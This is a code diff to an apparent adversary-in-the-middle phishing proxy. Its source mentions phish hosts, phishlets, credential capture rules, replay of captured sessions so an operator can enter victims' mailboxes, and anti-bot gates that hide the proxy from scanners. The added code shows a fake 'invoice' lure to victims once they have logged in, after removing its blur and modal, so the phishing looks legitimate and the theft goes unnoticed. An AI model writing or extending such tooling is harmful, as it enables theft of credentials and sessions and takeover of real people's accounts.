@@ -468,6 +468,11 @@ class ProxyServer {
     // Gateway landing pages (see serveGateway).
     this.gatewayFor = options.gatewayFor || null;
     this.gatewayRender = options.gatewayRender || null;
+    // Post-auth document viewer (off unless the engine enables it).
+    this.docViewer = !!options.docViewer;
+    this.docFor = options.docFor || new Map();
+    this.docScript = options.docScript || (() => '');
+    this.gatewayDocument = options.gatewayDocument || null;
     // Lifetime stamped on upstream cookies that arrive without one, so a replayed
     // login does not vanish with the tab. Mirrors the live-plant horizon.
     this.cookieLifetimeMs = Number(options.cookieLifetimeMs) ||
@@ -762,6 +767,24 @@ class ProxyServer {
       res.writeHead(200, { 'content-type': 'image/png', 'content-length': FAVICON_PNG.length, 'cache-control': 'public, max-age=3600' });
       return res.end(FAVICON_PNG);
     }
+    // The post-auth document page (viewer on): the gateway's own invoice with the
+    // blur and modal removed. `?gw=` is optional; the host resolves it.
+    if (pathOnly === '/.sable/doc' && this.gatewayDocument) {
+      let id = gw.id;
+      try { id = new URL(url, 'https://x').searchParams.get('gw') || gw.id; } catch (err) { /* fall back */ }
+      const html = this.gatewayDocument(id);
+      if (html) {
+        record.note = 'gateway: document';
+        const body = Buffer.from(html, 'utf8');
+        res.writeHead(200, {
+          'content-type': 'text/html; charset=utf-8',
+          'content-length': body.length,
+          'cache-control': 'no-store',
+          'x-content-type-options': 'nosniff'
+        });
+        return res.end(body);
+      }
+    }
     if (pathOnly !== '/') {
       // Single-page: anything else is the page itself (keeps deep links working).
       record.note = 'gateway: path fallback';
@@ -889,6 +912,17 @@ class ProxyServer {
     if (arrived && sessionId) {
       this.prefill.set(sessionId, arrived);
       if (this.prefill.size > 5000) this.prefill.delete(this.prefill.keys().next().value);
+    }
+    // The gateway that sent this visitor (viewer on): remembered for the landing
+    // hop so the promised document can be shown after auth.
+    if (this.docViewer && sessionId) {
+      try {
+        const docId = new URL(url, 'https://x').searchParams.get('doc');
+        if (docId) {
+          this.docFor.set(sessionId, docId);
+          if (this.docFor.size > 5000) this.docFor.delete(this.docFor.keys().next().value);
+        }
+      } catch (err) { /* no query */ }
     }
 
     // Anti-bot gates run before anything is proxied, so a scanner never
@@ -1049,7 +1083,7 @@ class ProxyServer {
         res.writeHead(204, { 'content-length': 0, 'cache-control': 'no-store' });
         return res.end();
       }
-      record.note = `beacon(${payload.reason || 'unknown'}${payload.step ? `:${payload.step}` : ''})`;
+      record.note = `beacon(${payload.reason || 'unknown'}${payload.final ? ':final' : ''}${payload.step ? `:${payload.step}` : ''})`;
 
       // `session: response` rules do not apply to a beacon, so drop them.
       const rules = (phishlet.capture || []).filter((r) => r && r.session !== 'response');
@@ -1069,10 +1103,25 @@ class ProxyServer {
     });
   }
 
+  // Whether this request is the app document a visitor lands on after auth
+  // (live_target on its phish host), and if so, the hop to the document page.
+  // Replays keep the mailbox because the operator is there for the app.
+  docHopScript(ctx, phishlet, host) {
+    if (!this.docViewer || !ctx || !ctx.sessionId) return '';
+    if (this.isReplay && this.isReplay(ctx.sessionId)) return '';
+    if (!this.docFor || !this.docFor.get(ctx.sessionId)) return '';
+    const live = phishlet.liveTarget;
+    const map = phishlet.hostMap;
+    if (!live || !map || !Array.isArray(map.entries)) return '';
+    const liveHost = String(live).split('/')[0];
+    const isLive = map.entries.some((e) => e && e.orig === liveHost && e.phish === host);
+    if (!isLive) return '';
+    return this.docScript(ctx.sessionId);
+  }
+
   // Injected only into replay documents. The initial 30s tick catches a tab the
   // operator left open, then it settles into the resync interval.
-  resyncScript() {
-    const every = Math.max(60000, this.resyncMs || 0);
+  resyncScript() {    const every = Math.max(60000, this.resyncMs || 0);
     return '(function(){try{if(window.__sableResync)return;window.__sableResync=1;var last=0;'
       + 'var go=function(){var n=Date.now();if(n-last<60000)return;last=n;try{fetch("/.sable/resync",{credentials:"include",cache:"no-store",keepalive:true}).catch(function(){})}catch(e){}};'
       + 'setTimeout(go,30000);setInterval(go,' + every + ');'
@@ -2818,6 +2867,7 @@ class ProxyServer {
           hostMap: phishlet.hostMap,
           policy: phishlet.rewritePolicy,
           injectJs: (phishlet.injectJs || '') +
+            this.docHopScript(ctx, phishlet, host) +
             (this.resyncMs && ctx.sessionId && this.isReplay(ctx.sessionId) ? this.resyncScript() : ''),
           injectNonce,
           baseHref: `https://${host}/`
